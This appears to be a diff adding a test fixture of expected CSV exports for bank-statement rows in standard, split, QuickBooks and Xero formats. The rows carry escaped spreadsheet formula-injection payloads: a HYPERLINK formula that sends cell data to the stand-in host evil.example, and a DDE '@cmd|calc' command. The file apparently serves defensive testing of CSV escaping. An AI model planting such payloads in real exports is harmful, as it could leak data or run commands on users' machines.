@@ -1,0 +1,29 @@
+H1 kind statement rows 4 check {"mm":[],"tc":true}
+--- standard
+Date,Description,Amount,Balance
+2026-11-02,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")",-25.00,975.00
+2026-11-03,"'+SUM(1,2)",-10.00,965.00
+2026-11-04,'@cmd|calc,5.00,970.00
+2026-11-05,"'-2+3 REFUND, ""quoted""",1.00,971.00
+
+--- split
+Date,Description,Debit,Credit,Balance
+2026-11-02,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")",25.00,,975.00
+2026-11-03,"'+SUM(1,2)",10.00,,965.00
+2026-11-04,'@cmd|calc,,5.00,970.00
+2026-11-05,"'-2+3 REFUND, ""quoted""",,1.00,971.00
+
+--- quickbooks
+Date,Description,Amount
+11/02/2026,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")",-25.00
+11/03/2026,"'+SUM(1,2)",-10.00
+11/04/2026,'@cmd|calc,5.00
+11/05/2026,"'-2+3 REFUND, ""quoted""",1.00
+
+--- xero
+*Date,*Amount,Payee,Description,Reference
+02/11/2026,-25.00,,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")",
+03/11/2026,-10.00,,"'+SUM(1,2)",
+04/11/2026,5.00,,'@cmd|calc,
+05/11/2026,1.00,,"'-2+3 REFUND, ""quoted""",
+
